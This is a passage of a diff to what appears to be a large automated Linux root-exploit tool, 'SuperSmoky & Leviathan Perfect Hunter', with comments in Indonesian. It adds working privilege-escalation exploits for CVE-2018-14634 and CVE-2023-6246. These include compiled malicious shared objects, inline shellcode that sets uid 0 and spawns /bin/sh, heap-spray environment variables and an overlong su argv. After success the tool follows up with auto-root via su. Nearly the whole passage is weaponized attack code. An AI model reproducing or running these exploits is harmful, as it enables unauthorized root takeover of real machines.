+        .rlim_cur = RLIM_INFINITY,
+        .rlim_max = RLIM_INFINITY,
+    };
+    if (setrlimit(RLIMIT_STACK, &stack_limit)) die();
+  }
+    execve(argv[0], (char * const *)argv, (char * const *)envp);
+    die();
+}
+'''
+
+
+def try_cve_2018_14634():
+    tag = "M80"
+    log("[*] M80 CVE-2018-14634 Mutagen Astronomy - create_elf_tables "
+        "(Qualys)")
+    if not _oldexp_arch_ok(tag):
+        return False
+    if not _which_tool("gcc"):
+        log("[!] M80 SKIP - gcc tak ada")
+        return False
+    kv = _kver_tuple()
+    rel = os.uname().release
+    if kv < (2, 6, 23):
+        log("[!] M80 SKIP - kernel %s di bawah commit b6a2fea39318 "
+            "(tak terdampak)" % rel)
+        return False
+    if kv >= (4, 15, 0):
+        log("[!] M80 SKIP - kernel %s >= 4.15 (fix da029c11e6b1 / "
+            "di luar rentang)" % rel)
+        return False
+    if _vendor_patched("CVE-2018-14634") is True:
+        log("[!] M80 SKIP - paket/changelog kernel sudah memuat fix "
+            "CVE-2018-14634")
+        return False
+    avail_mb = _oldexp_mem_avail_mb()
+    if avail_mb < 34 * 1024:
+        log("[!] M80 SKIP - MemAvailable %.1f GiB < 34 GiB (exploit "
+            "butuh ~32 GiB RAM)" % (avail_mb / 1024.0))
+        return False
+    suid = ""
+    for c in ("/usr/bin/su", "/bin/su", "/usr/bin/passwd", "/usr/bin/newgrp",
+              "/usr/bin/chsh", "/usr/bin/chfn", "/usr/bin/gpasswd",
+              "/usr/bin/mount", "/usr/bin/umount"):
+        try:
+            st = os.stat(c)
+        except OSError:
+            continue
+        if st.st_uid == 0 and (st.st_mode & 0o4000) and os.access(c, os.X_OK):
+            suid = c
+            break
+    if not suid:
+        log("[!] M80 SKIP - binary SUID root tak ditemukan")
+        return False
+    so_path = ""
+    for d in ("/tmp", "/dev/shm"):
+        if os.access(d, os.W_OK) and not _oldexp_noexec(d):
+            so_path = os.path.join(d, ".m80_pwn.so")
+            break
+    if not so_path:
+        log("[!] M80 SKIP - /tmp & /dev/shm noexec/tak tertulis")
+        return False
+    log("[*] M80 target SUID=%s .so=%s RAM=%.1fGiB" % (suid, so_path,
+                                                        avail_mb / 1024.0))
+    # root_cmd menyentuh /etc/pam.d/su -> backup dulu
+    _oldexp_backup_pam(tag)
+    so_src = "/tmp/.m80_so.c"
+    try:
+        with open(so_src, "w", encoding="utf-8") as f:
+            f.write(M80_SO_C)
+        cc = shutil.which("gcc") or shutil.which("cc")
+        p = subprocess.run([cc, "-shared", "-fPIC", "-O2", "-w",
+                            "-o", so_path, so_src],
+                           stdout=subprocess.PIPE, stderr=subprocess.STDOUT,
+                           timeout=120)
+        if p.returncode != 0 or not os.path.exists(so_path):
+            log("[-] M80 compile .so gagal: %s"
+                % (p.stdout or b"").decode(errors="replace")[-300:])
+            return False
+    except (OSError, subprocess.TimeoutExpired) as e:
+        log("[-] M80 compile .so: %s" % e)
+        return False
+    finally:
+        try:
+            os.remove(so_src)
+        except OSError:
+            pass
+    # adaptasi Qualys: LLP -> path .so (diganti di runtime), argv0 -> SUID
+    src = M80_C.replace('#define LLP "LD_LIBRARY_PATH=."',
+                        '#define LLP "%s"' % so_path)
+    src = src.replace('"./poc-suidbin"', '"%s"' % suid)
+    if '#define LLP "LD_LIBRARY_PATH=."' in src or '"./poc-suidbin"' in src:
+        log("[-] M80 gagal menyesuaikan sumber Qualys (placeholder tak "
+            "ketemu)")
+        try:
+            os.remove(so_path)
+        except OSError:
+            pass
+        return False
+    compiled, out = _oldexp_run(tag, src, ["-O2", "-w"], timeout=900)
+    try:
+        os.remove(so_path)
+    except OSError:
+        pass
+    if not compiled:
+        log("[-] M80 build gagal: %s" % out[-400:])
+        return False
+    _oldexp_show(out, n=20)
+    good, _p = _oldexp_ok("m80")
+    if good:
+        log("[+++] CVE-2018-14634 sukses - bukti uid=0(root) di "
+            "/tmp/.m80_proof")
+        auto_root_su("root")
+        return True
+    log("[-] CVE-2018-14634 gagal (kernel mungkin sudah fix / E2BIG / "
+        "LD_PRELOAD diabaikan suid)")
+    return False
+# --------------------------------------------------
+# METHOD 81: CVE-2023-6246 glibc __vsyslog_internal heap overflow
+#   Resep elpe-pinillo (hanya teruji Fedora 38, glibc 2.37): dir
+#   "libnss_...: pam_unix(su:auth)... tty=" berisi .so dengan nama yang
+#   cocok dengan path dlopen hasil overflow; su dipanggil dengan argv[0]
+#   30142 char + env P/I/F (spray heap) di bawah pty -> syslog ident
+#   meluber -> nss load relatif dari cwd -> konstruktor root_cmd.
+#   Gate ketat: Fedora + glibc 2.36-2.38 + changelog tanpa fix.
+# --------------------------------------------------
+M81_SH = r'''#!/bin/sh
+# CVE-2023-6246 - glibc __vsyslog_internal (resep elpe-pinillo/Fedora38).
+set -u
+PROOF=/tmp/.m81_proof
+if [ "${1:-}" != "--inner" ]; then
+    RC=$(cat)
+    printf '%s\n' "$RC" > /tmp/.m81_rc.sh || exit 0
+    chmod 700 /tmp/.m81_rc.sh
+    command -v python3 >/dev/null || { echo "[!] M81 SKIP - python3 tak ada"; exit 0; }
+    command -v gcc >/dev/null || { echo "[!] M81 SKIP - gcc tak ada"; exit 0; }
+    command -v script >/dev/null || { echo "[!] M81 SKIP - util-linux script (pty) tak ada"; exit 0; }
+    command -v ldd >/dev/null || { echo "[!] M81 SKIP - ldd tak ada"; exit 0; }
+    [ -u /usr/bin/su ] || { echo "[!] M81 SKIP - /usr/bin/su bukan SUID"; exit 0; }
+    GL=$(ldd --version 2>/dev/null | awk '{for(i=1;i<=NF;i++) if($i ~ /^[0-9]+\.[0-9]+/){split($i,b,"."); print b[1] "." b[2]; exit}}')
+    echo "[*] M81 glibc ${GL:-?}"
+    GM=${GL%%.*}
+    GN=${GL##*.}
+    if [ "$GM" != "2" ] || [ -z "$GN" ] || [ "$GN" -lt 36 ] 2>/dev/null || [ "$GN" -gt 38 ] 2>/dev/null; then
+        echo "[!] M81 SKIP - glibc ${GL:-?} di luar rentang terdampak 2.36-2.38"
+        exit 0
+    fi
+    if command -v rpm >/dev/null 2>&1; then
+        if rpm -q --changelog glibc 2>/dev/null | grep -q 'CVE-2023-6246'; then
+            echo "[!] M81 SKIP - changelog glibc sudah memuat fix CVE-2023-6246"
+            exit 0
+        fi
+    fi
+    if [ -r /usr/share/doc/libc6/changelog.Debian.gz ]; then
+        if zgrep -q 'CVE-2023-6246' /usr/share/doc/libc6/changelog.Debian.gz 2>/dev/null; then
+            echo "[!] M81 SKIP - changelog Debian sudah memuat fix CVE-2023-6246"
+            exit 0
+        fi
+    fi
+    OSID=$(. /etc/os-release 2>/dev/null; echo "${ID:-}")
+    if [ "$OSID" != "fedora" ]; then
+        echo "[!] M81 SKIP - exploit hanya teruji di Fedora (ID=${OSID:-?}); gate ketat"
+        exit 0
+    fi
+    echo "[*] M81 gate lolos - jalankan di bawah pty"
+    { sleep 2; printf '\n\n\n\n\n'; sleep 10; } | script -qec "sh \"$0\" --inner" /dev/null
+    i=0
+    while [ "$i" -lt 15 ]; do
+        grep -q 'uid=0(root)' "$PROOF" 2>/dev/null && break
+        sleep 1
+        i=$((i+1))
+    done
+    rm -f /tmp/.m81_rc.sh
+    if grep -q 'uid=0(root)' "$PROOF" 2>/dev/null; then
+        echo "[++] M81 bukti root OK"
+    else
+        echo "[-] M81 gagal - overflow tak kena / layout heap tak cocok (hanya teruji Fedora 38)"
+    fi
+    exit 0
+fi
+# ---- inner: di bawah pty, cwd = workdir ----
+uid=$(id -u)
+user=$(whoami)
+tty=$(tty 2>/dev/null || echo /dev/pts/0)
+tty_number=$(basename "$tty")
+folder_name="libnss_AAAAAAAAAA: pam_unix(su:auth): authentication failure; logname= uid=$uid euid=0 tty="
+rm -rf -- "$folder_name"
+mkdir -p "$folder_name/dev/pts" || { echo "[!] M81 mkdir folder gagal"; exit 0; }
+cat > m81_sc.c <<'SEOF'
+static char *m81_av[] = {"/bin/sh", "/tmp/.m81_rc.sh", 0};
+static void __attribute__((constructor)) _init(void) {
+  __asm__ volatile(
+      "addq $64, %%rsp;"
+      "movq $105, %%rax; xor %%rdi, %%rdi; syscall;"
+      "movq $106, %%rax; xor %%rdi, %%rdi; syscall;"
+      "movq $59, %%rax; movq %0, %%rdi; movq %1, %%rsi; xor %%rdx, %%rdx; syscall;"
+      "movq $60, %%rax; xor %%rdi, %%rdi; syscall;"
+      :: "r"("/bin/sh"), "r"(m81_av)
+      : "rax", "rdi", "rsi", "rdx", "rcx", "r11", "memory");
+}
+SEOF
+gcc -w -O3 -shared -nostdlib \
+  -o "$folder_name/dev/pts/$tty_number ruser=$user rhost=  user=roo.so.2" \
+  m81_sc.c || { echo "[!] M81 compile .so gagal"; exit 0; }
+cat > exploit.py <<'PYEOF'
+import os
+
+
+def main():
+    os.environ['LANG'] = 'en_US.UTF-8'
+    os.environ['A'] = 'a'
+    os.environ['P'] = 'p' * 0xd5
+    os.environ['I'] = 'i' * 0xc5
+    os.environ['F'] = 'f' * 0x55
+    whitelist_option = "-w" + "A,A,A,A,A,P,F,I,A,A," * 5 + "A," * 2440
+    prog_name = "A" * 30142
+    args = [prog_name, whitelist_option]
+    os.execve("/usr/bin/su", args, env=os.environ)
+
+
+if __name__ == "__main__":
+    main()
+PYEOF
+echo "[*] M81 jalankan su terpicu overflow (argv0 panjang)..."
+python3 exploit.py
+i=0
+while [ "$i" -lt 10 ]; do
+    grep -q 'uid=0(root)' "$PROOF" 2>/dev/null && break
+    sleep 1
+    i=$((i+1))
+done
+rm -rf -- "$folder_name"
+if grep -q 'uid=0(root)' "$PROOF" 2>/dev/null; then
+    echo "[++] M81 inner: bukti root OK"
+else
+    echo "[-] M81 inner: su selesai tanpa bukti"
+fi
+exit 0
+'''
+
+
+def try_cve_2023_6246():
+    tag = "M81"
+    log("[*] M81 CVE-2023-6246 glibc __vsyslog_internal -> root "
+        "(resep Fedora 38)")
+    if not shutil.which("gcc") or not shutil.which("python3"):
+        log("[!] M81 SKIP - gcc/python3 tak ada")
+        return False
+    # root_cmd menyentuh /etc/pam.d/su -> backup dulu
+    _oldexp_backup_pam(tag)
+    ran, out = _ovl_sh_run("M81", M81_SH, timeout=180)
+    if not ran:
+        log("[-] M81 build/exploit gagal: %s" % out[-400:])
+        return False
+    _oldexp_show(out, n=30)
+    good, _p = _oldexp_ok("m81")
+    if good:
+        log("[+++] CVE-2023-6246 sukses - bukti uid=0(root) di "
+            "/tmp/.m81_proof")
+        auto_root_su("root")
+        return True
+    log("[-] CVE-2023-6246 gagal (glibc terpatch / layout heap tak cocok)")
+    return False
+
+
 def main():
     log("=" * 55)
     log("  SuperSmoky & Leviathan Perfect Hunter")
@@ -106968,6 +107956,12 @@ def main():
         ("M72", try_cve_2022_34918, True, False),
         ("M74", try_cve_2022_0492, True, False),
         ("M75", try_cve_2018_18955, True, False),
+        ("M76", try_cve_2019_14287, True, False),
+        ("M77", try_cve_2023_22809, True, False),
+        ("M78", try_cve_2019_18634, True, False),
+        ("M79", try_cve_2024_48990, True, False),
+        ("M80", try_cve_2018_14634, True, False),
+        ("M81", try_cve_2023_6246, True, False),
     ]
     for name, fn, needs_suid, needs_cf in methods:
         if needs_suid and suid_blockers:
